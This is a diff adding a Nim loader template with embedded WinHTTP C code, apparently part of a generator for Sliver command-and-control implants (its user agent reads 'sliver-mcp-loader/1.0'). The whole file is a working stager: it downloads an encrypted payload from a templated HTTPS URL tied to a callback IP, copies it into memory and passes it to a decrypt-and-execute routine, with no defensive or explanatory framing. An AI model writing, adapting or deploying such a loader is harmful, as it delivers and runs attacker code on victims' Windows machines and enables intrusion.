@@ -1,0 +1,102 @@
+__COMMON__
+
+const
+  CallbackIP = __CALLBACK_IP__
+  PayloadURL = __PAYLOAD_URL__
+
+{.emit: """
+#include <winhttp.h>
+#include <wchar.h>
+#include <stdlib.h>
+
+void loader_free(void *memory) { free(memory); }
+
+int loader_download(const char *url, unsigned char **output, size_t *outputLength) {
+  *output = NULL;
+  *outputLength = 0;
+  int wideLength = MultiByteToWideChar(CP_UTF8, 0, url, -1, NULL, 0);
+  if (wideLength <= 1) return 0;
+  WCHAR *wideURL = (WCHAR *)calloc((size_t)wideLength, sizeof(WCHAR));
+  if (!wideURL) return 0;
+  MultiByteToWideChar(CP_UTF8, 0, url, -1, wideURL, wideLength);
+
+  URL_COMPONENTS parts;
+  memset(&parts, 0, sizeof(parts));
+  parts.dwStructSize = sizeof(parts);
+  parts.dwHostNameLength = (DWORD)-1;
+  parts.dwUrlPathLength = (DWORD)-1;
+  parts.dwExtraInfoLength = (DWORD)-1;
+  if (!WinHttpCrackUrl(wideURL, 0, 0, &parts) || parts.nScheme != INTERNET_SCHEME_HTTPS) {
+    free(wideURL);
+    return 0;
+  }
+  WCHAR *host = (WCHAR *)calloc((size_t)parts.dwHostNameLength + 1, sizeof(WCHAR));
+  WCHAR *path = (WCHAR *)calloc((size_t)parts.dwUrlPathLength + (size_t)parts.dwExtraInfoLength + 1, sizeof(WCHAR));
+  if (!host || !path) {
+    free(host); free(path); free(wideURL);
+    return 0;
+  }
+  wcsncpy(host, parts.lpszHostName, parts.dwHostNameLength);
+  wcsncpy(path, parts.lpszUrlPath, parts.dwUrlPathLength);
+  if (parts.dwExtraInfoLength)
+    wcsncat(path, parts.lpszExtraInfo, parts.dwExtraInfoLength);
+
+  HINTERNET session = WinHttpOpen(L"sliver-mcp-loader/1.0", WINHTTP_ACCESS_TYPE_NO_PROXY,
+                                  WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+  HINTERNET connection = NULL, request = NULL;
+  unsigned char *buffer = NULL;
+  size_t used = 0;
+  int success = 0;
+  if (session) {
+    WinHttpSetTimeouts(session, 30000, 30000, 30000, 30000);
+    connection = WinHttpConnect(session, host, parts.nPort, 0);
+  }
+  if (connection)
+    request = WinHttpOpenRequest(connection, L"GET", path, NULL, WINHTTP_NO_REFERER,
+                                 WINHTTP_DEFAULT_ACCEPT_TYPES, WINHTTP_FLAG_SECURE);
+  if (request && WinHttpSendRequest(request, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                                    WINHTTP_NO_REQUEST_DATA, 0, 0, 0) &&
+      WinHttpReceiveResponse(request, NULL)) {
+    DWORD status = 0, statusSize = sizeof(status);
+    if (WinHttpQueryHeaders(request, WINHTTP_QUERY_STATUS_CODE | WINHTTP_QUERY_FLAG_NUMBER,
+                            WINHTTP_HEADER_NAME_BY_INDEX, &status, &statusSize,
+                            WINHTTP_NO_HEADER_INDEX) && status == 200) {
+      for (;;) {
+        DWORD available = 0;
+        if (!WinHttpQueryDataAvailable(request, &available)) break;
+        if (available == 0) { success = used > 0; break; }
+        unsigned char *grown = (unsigned char *)realloc(buffer, used + available);
+        if (!grown) break;
+        buffer = grown;
+        DWORD received = 0;
+        if (!WinHttpReadData(request, buffer + used, available, &received)) break;
+        used += received;
+        if (received == 0) { success = used > 0; break; }
+      }
+    }
+  }
+  if (success) {
+    *output = buffer;
+    *outputLength = used;
+  } else {
+    free(buffer);
+  }
+  if (request) WinHttpCloseHandle(request);
+  if (connection) WinHttpCloseHandle(connection);
+  if (session) WinHttpCloseHandle(session);
+  free(host); free(path); free(wideURL);
+  return success;
+}
+""" .}
+
+proc download(url: cstring, output: ptr ptr byte, outputLength: ptr csize_t): cint {.importc: "loader_download", nodecl.}
+proc freeDownload(memory: pointer) {.importc: "loader_free", nodecl.}
+
+var downloaded: ptr byte
+var downloadedLength: csize_t
+if download(PayloadURL.cstring, addr downloaded, addr downloadedLength) != 1 or downloadedLength == 0:
+  quit("HTTPS payload download failed for callback " & CallbackIP, 1)
+var encrypted = newSeq[byte](int(downloadedLength))
+copyMem(addr encrypted[0], downloaded, int(downloadedLength))
+freeDownload(downloaded)
+executeDecrypted(encrypted)
